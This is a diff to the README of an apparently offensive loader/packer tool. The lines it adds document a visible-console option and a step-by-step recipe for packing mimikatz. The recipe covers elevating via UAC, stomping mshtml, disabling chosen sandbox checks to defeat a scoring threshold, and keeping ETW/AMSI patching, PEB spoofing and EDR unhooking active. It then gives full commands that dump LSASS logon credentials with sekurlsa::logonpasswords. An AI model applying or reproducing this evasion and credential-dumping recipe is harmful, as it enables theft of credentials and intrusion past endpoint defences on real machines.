@@ -36,6 +36,9 @@ Loader:
   --unhook                   Restore original .text bytes in ntdll/kernel32/
                              kernelbase from \KnownDlls\ clean copies
                              (overwrites EDR inline hooks before any payload syscall)
+  --show-console             Show the CUI payload's console window and rebind
+                             stdin/stdout/stderr to it  [default: hidden]
+                             (interactive payloads: mimikatz, REPLs, CLIs)
 
 Payload  (PE/DLL only, silently ignored for shellcode):
   --export <name>            DLL export to invoke after DllMain
@@ -112,6 +115,7 @@ Examples:
   Builder.exe implant.exe     notepad.exe --clone-meta C:\Windows\System32\notepad.exe
   Builder.exe implant.exe     notepad.exe --clone-meta notepad.exe --pfx self.pfx
   Builder.exe implant.exe     packed.exe  --uac
+  Builder.exe mimikatz.exe    mimi.exe    --show-console --preset WEB --uac --disable uptime,screen,files
   Builder.exe implant.exe     notepad.exe --uac --clone-meta notepad.exe --pfx self.pfx
 ```
 
@@ -280,6 +284,53 @@ Builder.exe implant.exe packed.exe --disable peb,spoofing
 ```
 
 `--disable all` ORs **every** token (OPSEC + sandbox/debug checks) and sets the `EVASION_FLAG_NO_ALL` fast-exit shortcut. To keep OPSEC features on while skipping only the checks, list the check tokens explicitly instead of `all`.
+
+</details>
+
+<details>
+<summary><b>Interactive payloads — visible console (mimikatz / REPLs)</b></summary>
+
+`RunPE` allocates a console for every CUI payload because its CRT expects one, but keeps it hidden and leaves the std handles inherited from the parent shell in place. `--show-console` does two things: shows the window, and rebinds `stdin`/`stdout`/`stderr` to `CONIN$`/`CONOUT$` of the new console — `AllocConsole` never replaces handles that are already set, so without the rebind an interactive payload keeps writing to the console it was launched from and reads the wrong input buffer.
+
+With `--show-console` the console is created **before** module stomping. The stomp host DLLs (`mshtml`, `msi`, `dbghelp`, …) pull in the legacy `msvcrt.dll`, whose `_ioinit` binds fds 0/1/2 inside its `DllMain` — allocating the console any later leaves them bound to nothing for the rest of the process lifetime. The symptom is a mimikatz window with the right title, an empty screen, a blinking cursor and one core pegged at 100% (`wprintf` writes nothing, `fgetws` returns EOF in a tight loop). Payloads built against ucrt (static CRT) initialise stdio at their own entry point and never show it.
+
+mimikatz is the canonical case: it ships as an EXE (so `--export` is not an option), and its prompt is interactive.
+
+```
+Builder.exe mimikatz.exe mimi.exe --show-console --preset WEB --uac --disable uptime,screen,files
+mimi.exe
+mimikatz # privilege::debug
+mimikatz # sekurlsa::logonpasswords
+```
+
+Why exactly these flags:
+
+- `--show-console` — window and rebind are one switch; the window alone would be visible but dead to keyboard input.
+- `--preset WEB` — `mshtml.dll` (~17 MB `.text`) is the only pool entry that reliably fits a ~1 MB compressed mimikatz. Stomping needs a host section with `VirtualSize >= payloadSize`; Phase 9 prints the per-DLL verdict (`OK` / `TOO SMALL`) before packing, so you never ship a build that dies at `Loader_Die(33)`.
+- `--uac` — mimikatz needs SeDebugPrivilege for LSASS access; the manifest makes the packed process start elevated.
+- `--disable uptime,screen,files` — this is the whole trick. The four sandbox checks are **scored**, and the loader only bails at `score >= 2` (`Evasion_RunChecks`). Disabling three of them leaves `cpu` as the only scorer, so the soft path can never reach the threshold — on any machine, with or without a 1024 px screen, fresh profile or two-minute uptime. Everything else stays armed.
+
+What stays on, and why it is safe for mimikatz:
+
+- `etw`, `amsi`, `spoofing`, `peb`, `tls`, `hammer` — no bearing on the payload's console or its DLLs. In particular the PEB spoof can stay enabled: it rewrites `ImagePathName`/`CommandLine`, which only matters when you pass commands on the command line (see below). Interactively, `argc == 1` is exactly what mimikatz wants, and the process keeps showing up as the spoof name instead of `mimi.exe`.
+- `blockdlls` — `MicrosoftSignedOnly` only blocks non-Microsoft-signed `LoadLibrary` calls. mimikatz pulls `cryptdll`, `secur32`, `bcrypt`, `ncrypt`, `vaultcli`, `samlib` and friends, all Microsoft-signed. Drop it only if you load a third-party plugin (`mimilib`).
+- `debugger`, `api-emu`, `exec-ctrl`, `sleep-fwd` — hard checks, but each one only fires when its condition is genuinely true (debugger attached, emulated API, second concurrent instance, accelerated clock). On a normal box they are free.
+- `cpu` — left armed on purpose: it is the one soft check that still costs you nothing after the other three are gone.
+
+What not to reach for:
+
+- `--disable all` — it also kills the ETW/AMSI patches, PEB spoof, call-stack spoofing and blockdlls, buying nothing: the three soft checks above are the only ones that misfire in a lab, and they are already handled.
+- `--export winexec --arg "..."` — two independent reasons it cannot work. `RunPE` invokes the export only inside `if (bIsDll)`, so an EXE payload ignores `--export` silently (Builder does not warn for PE inputs), and `EXPORT_FUNC_T` is `VOID (WINAPI*)(LPCSTR)` while mimikatz's `winexec` takes `wchar_t*` — the command would arrive as a single ANSI byte.
+- `--keep-alive` — the payload blocks in its own prompt loop, so `RunPE` never returns and the flag has nothing to keep alive. It matters only for beacons that return from their entry point.
+
+Commands can also be passed on the packed exe's command line; mimikatz parses `argv` exactly as in its own binary:
+
+```
+Builder.exe mimikatz.exe mimi.exe --preset WEB --uac --disable peb,uptime,screen,files
+mimi.exe "log C:\lab\mimi.log" "privilege::debug" "sekurlsa::logonpasswords" exit
+```
+
+This form additionally needs `--disable peb`: `Opsec_SpoofPeb` rewrites both `ImagePathName` and `CommandLine`, so the payload CRT would see `argc == 1` and drop into the interactive prompt instead of running your commands. Without `--show-console` the output lands in a hidden console — write it to a file with mimikatz's own `log` command.
 
 </details>
 
